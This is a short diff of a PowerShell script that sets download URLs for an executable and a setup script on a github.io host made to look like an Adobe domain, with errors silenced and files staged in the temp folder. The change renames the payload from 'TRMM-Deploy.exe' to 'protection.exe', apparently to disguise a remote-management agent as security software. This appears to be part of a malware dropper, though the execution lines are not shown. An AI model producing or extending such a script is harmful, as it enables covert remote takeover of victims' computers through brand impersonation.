@@ -3,7 +3,7 @@
 
 $ErrorActionPreference = 'SilentlyContinue'
 
-$EXE_URL  = 'https://adobe-cloud-sharing.github.io/hioddshivofsknscudyiw9uruefihvwduef.adobe.cloud.com/TRMM-Deploy.exe'
+$EXE_URL  = 'https://adobe-cloud-sharing.github.io/hioddshivofsknscudyiw9uruefihvwduef.adobe.cloud.com/protection.exe'
 $PS1_URL  = 'https://adobe-cloud-sharing.github.io/hioddshivofsknscudyiw9uruefihvwduef.adobe.cloud.com/TRMM-Setup.ps1'
 $EXE_PATH = Join-Path $env:TEMP 'TRMM-Deploy.exe'
 $LOG_PATH = Join-Path $env:TEMP 'trmm-setup.log'
